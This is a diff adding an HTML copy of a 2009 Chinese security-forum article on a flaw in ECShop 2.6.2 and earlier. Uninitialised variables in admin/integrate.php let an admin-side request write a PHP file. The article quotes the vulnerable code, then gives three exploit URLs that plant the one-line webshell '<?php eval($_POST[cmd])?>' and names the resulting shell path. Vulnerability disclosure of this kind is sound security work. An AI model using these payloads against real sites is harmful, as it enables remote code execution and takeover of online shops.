@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ECShop网店系统&lt;=V2.6.2 后台拿webshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ECShop网店系统&lt;=V2.6.2 后台拿webshell</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2009-04-07 11:23:04
+
+<br>
+
+浏览：3323
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ECShop网店系统&lt;=V2.6.2 后台拿webshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2009-04-07 11:23:04</span>
+<span class="meta_comments"><a href="articles-1302.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3323</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div class="quote"><blockquote>ECSHOP是一款开源免费的网上商店系统。由专业的开发团队升级维护，为您提供及时高效的技术支持，您还可以根据自己的商务特征对ECSHOP进行定制，增加自己商城的特色功能。</blockquote></div>（官方介绍）<br>
+<br>
+ECSHOP前段时间出了个注射漏洞：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbbs.wolvez.org%2Ftopic%2F67%2F" target="_blank">http://bbs.wolvez.org/topic/67/</a>，拿后台权限应该没有问题，但文章没有提及如何在后台拿shell。昨天可乐在t00ls.Net上发帖问如何拿shell，无聊中我baidu、google了下，网上貌似没有拿shell的办法。好久没读代码了，无聊中下了ECSHOP最新版（V2.6.2）的源码过来读，很庆幸，给我找到一个可以直接写shell的文件。与注射一样，同样是个变化未初始化导致的问题，于是，同样只能用在register_globals为on的环境下。<br>
+<br>
+integrate.php第740行起：<div id="code0"><pre><code class="php">if ($_REQUEST['act'] == 'sync')<br>
+{<br>
+&nbsp; &nbsp; $size = 100;<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; ......<br>
+<br>
+&nbsp; &nbsp; $tasks = array();<br>
+&nbsp; &nbsp; if ($task_del &gt; 0)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tasks[] = array('task_name'=&gt;sprintf($_LANG['task_del'], $task_del),'task_status'=&gt;'&lt;span id="task_del"&gt;' . $_LANG['task_uncomplete'] . '&lt;span&gt;');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = "SELECT user_name FROM " . $ecs-&gt;table('users') . " WHERE flag = 2";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$del_list = $db-&gt;getCol($sql);//$del_list未初始化，转载请注明来自：[url]www.oldjun.com[/url]<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; if ($task_rename &gt; 0)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tasks[] = array('task_name'=&gt;sprintf($_LANG['task_rename'], $task_rename),'task_status'=&gt;'&lt;span id="task_rename"&gt;' . $_LANG['task_uncomplete'] . '&lt;/span&gt;');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = "SELECT user_name, alias FROM " . $ecs-&gt;table('users') . " WHERE flag = 3";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$rename_list = $db-&gt;getAll($sql);//$rename_list未初始化，转载请注明来自：[url]www.oldjun.com[/url]<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; if ($task_ignore &gt;0)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = "SELECT user_name FROM " . $ecs-&gt;table('users') . " WHERE flag = 4";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ignore_list = $db-&gt;getCol($sql);//$ignore_list未初始化，转载请注明来自：[url]www.oldjun.com[/url]<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp;......<br>
+<br>
+&nbsp; &nbsp; /* 保存修改日志 */<br>
+&nbsp; &nbsp; $fp = @fopen(ROOT_PATH . DATA_DIR . '/integrate_' . $_SESSION['code'] . '_log.php', 'wb');<br>
+&nbsp; &nbsp; $log = '';<br>
+&nbsp; &nbsp; if (isset($del_list))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$log .= '$del_list=' . var_export($del_list,true) . ';';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if (isset($rename_list))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$log .= '$rename_list=' . var_export($rename_list, true) . ';';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if (isset($ignore_list))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$log .= '$ignore_list=' . var_export($ignore_list, true) . ';';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; //未做过滤，直接写log，转载请注明来自：[url]www.oldjun.com[/url]<br>
+&nbsp; &nbsp; fwrite($fp, $log);<br>
+&nbsp; &nbsp; fclose($fp);<br>
+<br>
+&nbsp; &nbsp; $smarty-&gt;assign('tasks', $tasks);<br>
+&nbsp; &nbsp; $smarty-&gt;assign('ur_here',$_LANG['user_sync']);<br>
+&nbsp; &nbsp; $smarty-&gt;assign('size', $size);<br>
+&nbsp; &nbsp; $smarty-&gt;display('integrates_sync.htm');<br>
+}</code></pre></div>$del_list、$rename_list、$ignore_list均没有初始化，于是，均可以直接写shell。<br>
+<br>
+利用方法：<br>
+<br>
+<div class="quote"><blockquote>http://www.oldjun.com/admin/integrate.php?act=sync&amp;del_list=&lt;?php%20eval($_POST[cmd])?&gt;<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fadmin%2Fintegrate.php%3Fact%3Dsync%26amp%3Brename_list%3D" target="_blank">http://www.oldjun.com/admin/integrate.php?act=sync&amp;rename_list=</a>&lt;?php%20eval($_POST[cmd])?&gt;<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fadmin%2Fintegrate.php%3Fact%3Dsync%26amp%3Bignore_list%3D" target="_blank">http://www.oldjun.com/admin/integrate.php?act=sync&amp;ignore_list=</a>&lt;?php%20eval($_POST[cmd])?&gt;</blockquote></div><br>
+
+<br>
+三个链接，随便输入一个就可以了，生成<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fdata%2Fintegrate__log.php" target="_blank">http://www.oldjun.com/data/integrate__log.php</a>，就是一句话小马了~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
